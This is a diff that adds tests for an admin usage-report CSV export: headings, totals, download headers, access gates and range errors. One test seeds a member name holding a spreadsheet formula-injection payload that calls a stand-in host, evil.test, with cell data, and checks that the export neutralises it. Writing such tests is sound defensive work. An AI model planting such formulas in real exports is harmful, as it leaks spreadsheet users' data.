@@ -39,11 +39,19 @@ is not a pass.
 | M12 | ``requested_window`` loses its 422 on the span (run on 2026-12-22) | ``test_b_366_days_is_422_and_365_days_is_200`` |
 | M13 | ``range_window`` cuts ``hi`` at midnight ON ``end``, one day early (2026-12-22) | ``test_a_november_counts_its_30_days_only`` |
 | M14 | ``requested_window`` loses its two date bounds (fix round 1, 2026-12-22) | ``test_b_an_unanswerable_range_is_422_before_any_read[start=9999-12-31…]`` |
+| M15 | ``report_csv`` writes with a bare ``csv.writer``, with no formula guard (2026-12-22) | ``test_csv_c_a_formula_name_is_guarded`` |
+| M16 | ``CSV_HEADINGS`` and each member line gain an ``Email`` column (2026-12-22) | ``test_csv_c_the_file_holds_the_rows_and_numbers_of_the_table`` |
 
 **ORG-USAGE-2b** (task 6260) adds the range, items (a) and (b) of
 ORG-USAGE-2. The fixture seeds the ``member`` of org A in November 2025, at
 fixed UTC times on the two India edges. Those rows are years outside the
 default 7 days and the 90-day last-active read, so the tests above do not move.
+
+**ORG-USAGE-2c** (task 6260) adds the CSV, done-when (c) of ORG-USAGE-2.
+``GET /admin/usage/members.csv`` must hold the rows and the numbers of the
+JSON of the same range, the headings of the tab, and no other column. It
+keeps the gates and the 422s of the report. A name gets the formula guard,
+and a credit that the Console did not give is an empty cell.
 
 ``test_k_two_orgs_never_leak`` is a positive control of FORCE RLS and of the
 org predicates together. A drop of one predicate leaves the other guard, so
@@ -1061,4 +1069,162 @@ async def test_b_the_range_keeps_the_gates(ns) -> None:
     """A manager gets 403 for a range too, before any read."""
     r = await _get(ns, _email("manager"), path=_range(date(2025, 11, 1), date(2025, 11, 30)))
     assert r.status_code == 403, r.text
+    assert ns.console.calls == []
+
+
+# ── ORG-USAGE-2c: the CSV (§12.8, ORG-USAGE-2 item 2, done-when (c)) ────────
+
+CSV_PATH = f"{PATH}.csv"
+
+def _november_credits() -> tuple[int, dict[str, Any]]:
+    """The Console answer of the CSV tests: credits for two members, credits
+    of no member and of a stranger, over the 30 days of November."""
+    return 200, {"windowDays": 30, "rows": [
+        {"member": _email("member"), "calls": 3, "credits": "2.5000"},
+        {"member": _email("admin"), "calls": 1, "credits": "1.2500"},
+        {"member": "unattributed", "calls": 4, "credits": "1.0000"},
+        {"member": "stranger@else.test", "calls": 1, "credits": "0.1250"},
+    ]}
+
+
+def _csv_lines(r: httpx.Response) -> list[list[str]]:
+    import csv
+    import io
+
+    text_body = r.content.decode("utf-8")
+    assert text_body.startswith("\ufeff"), "the file has no BOM"
+    return list(csv.reader(io.StringIO(text_body[1:])))
+
+
+def _november(path: str = CSV_PATH) -> str:
+    return f"{path}?start=2025-11-01&end=2025-11-30"
+
+
+async def test_csv_c_the_file_holds_the_rows_and_numbers_of_the_table(ns) -> None:
+    """Done-when (c). The CSV of a range holds the rows and the numbers of the
+    JSON of the same range, the headings of the tab, and no other column."""
+    from gateway.routes.admin.usage import CSV_HEADINGS, CSV_REST_WORDS
+
+    ns.console.reply = _november_credits()
+    body = (await _get(ns, _email("admin"), path=_november(PATH))).json()
+    r = await _get(ns, _email("admin"), path=_november())
+    assert r.status_code == 200, r.text
+    lines = _csv_lines(r)
+    assert tuple(lines[0]) == CSV_HEADINGS
+    assert all(len(line) == len(CSV_HEADINGS) for line in lines)
+
+    members = lines[1:1 + len(body["rows"])]
+    assert len(members) == len(body["rows"])
+    by_name: dict[str, list[str]] = {}
+    for line in members:
+        by_name[line[0].removesuffix(" (invited)").removesuffix(" (suspended)")] = line
+    for row in body["rows"]:
+        line = by_name[row["name"] or row["email"]]
+        assert line[1:] == [
+            str(row["days_active"]), str(row["questions"]), row["credits"],
+            str(len(row["apps"])), row["last_active"] or "Not in 90 days",
+        ], row["email"]
+        if row["status"] != "active":
+            assert line[0].endswith(f" ({row['status']})")
+    member = by_name[_email("member")]
+    assert member[1:4] == ["3", "3", "2.5000"]  # the November numbers
+
+    rest, company = lines[1 + len(body["rows"]):]
+    assert rest == [CSV_REST_WORDS, "", "", body["rest"]["credits"], "", ""]
+    c = body["company"]
+    assert company[0].startswith(f"Company: {c['used']} of {c['members']} members used the app")
+    assert company[1:] == ["", str(c["questions"]), c["credits"], "", ""]
+    # The AI column adds up to the company total (§12.3).
+    assert sum(Decimal(line[3]) for line in lines[1:-1]) == Decimal(c["credits"])
+    # The rupee value shows only on the company line (D273 point 5).
+    assert "₹" in company[0]
+    assert not any("₹" in cell for line in lines[:-1] for cell in line)
+    # No content of a message or a task (§12.5 rule 5).
+    assert "never shown" not in r.content.decode("utf-8")
+
+
+async def test_csv_the_headers_name_the_file_by_its_two_days(ns) -> None:
+    ns.console.reply = _november_credits()
+    r = await _get(ns, _email("admin"), path=_november())
+    assert r.status_code == 200, r.text
+    assert r.headers["content-type"] == "text/csv; charset=utf-8"
+    assert r.headers["content-disposition"] == (
+        'attachment; filename="usage-2025-11-01-to-2025-11-30.csv"')
+    assert r.headers["cache-control"] == "no-store"
+    assert r.headers["x-export-rows"] == str(len(_csv_lines(r)) - 3)
+    # With no range, the file names the default 7 India days.
+    today = datetime.now(IST).date()
+    r = await _get(ns, _email("admin"), path=CSV_PATH)
+    assert r.status_code == 200, r.text
+    assert r.headers["content-disposition"] == (
+        f'attachment; filename="usage-{(today - timedelta(days=6)).isoformat()}'
+        f'-to-{today.isoformat()}.csv"')
+
+
+async def test_csv_unavailable_credits_are_empty_cells(ns) -> None:
+    """``ai.available`` false: each credit cell is empty, never 0, and the
+    file has no rest line, as the tab has none."""
+    from gateway.routes.admin.usage import CSV_REST_WORDS
+
+    ns.console.wired = False
+    r = await _get(ns, _email("admin"), path=_november())
+    assert r.status_code == 200, r.text
+    lines = _csv_lines(r)
+    assert all(line[3] == "" for line in lines[1:])
+    assert not any(line[0] == CSV_REST_WORDS for line in lines)
+    member = next(line for line in lines if line[0] == _email("member"))
+    assert member[1:3] == ["3", "3"]
+
+
+async def test_csv_c_a_formula_name_is_guarded(ns) -> None:
+    """A name is member text. A member named ``=HYPERLINK(...)`` exports with
+    a leading ``'``, so a spreadsheet shows the text and runs nothing."""
+    evil = '=HYPERLINK("https://evil.test/?d="&A1,"Click")'
+    with ns.p.admin_engine.begin() as c:
+        c.execute(text("UPDATE app_user SET display_name = :n WHERE email = :e"),
+                  {"n": evil, "e": _email("idle")})
+    try:
+        r = await _get(ns, _email("admin"), path=_november())
+        assert r.status_code == 200, r.text
+        names = [line[0] for line in _csv_lines(r)[1:]]
+        assert "'" + evil in names
+        assert evil not in names
+    finally:
+        with ns.p.admin_engine.begin() as c:
+            c.execute(text("UPDATE app_user SET display_name = email WHERE email = :e"),
+                      {"e": _email("idle")})
+
+
+@pytest.mark.parametrize("query", [
+    "start=2024-01-01&end=2024-12-31",
+    "start=2025-11-30&end=2025-11-01",
+    "start=2025-11-01",
+])
+async def test_csv_b_a_bad_range_is_422_before_any_read(ns, monkeypatch, query) -> None:
+    from gateway.routes.admin import usage
+
+    def _no_session() -> Any:
+        raise AssertionError("a refused range opened a database session")
+
+    monkeypatch.setattr(usage, "_tenant_session", _no_session)
+    r = await _get(ns, _email("admin"), path=f"{CSV_PATH}?{query}")
+    assert r.status_code == 422, r.text
+    assert "content-disposition" not in r.headers
+    assert ns.console.calls == []
+
+
+@pytest.mark.parametrize("key", ["manager", "member"])
+async def test_csv_a_manager_and_a_member_get_403_and_no_console_call(ns, key) -> None:
+    r = await _get(ns, _email(key), path=_november())
+    assert r.status_code == 403, r.text
+    assert "content-disposition" not in r.headers
+    assert ns.console.calls == []
+
+
+async def test_csv_an_org_off_the_flag_gets_404(ns, monkeypatch) -> None:
+    from acb_common import get_settings
+
+    monkeypatch.setattr(get_settings(), "member_usage_orgs", ns.b, raising=False)
+    r = await _get(ns, _email("admin"), path=_november())
+    assert r.status_code == 404, r.text
     assert ns.console.calls == []
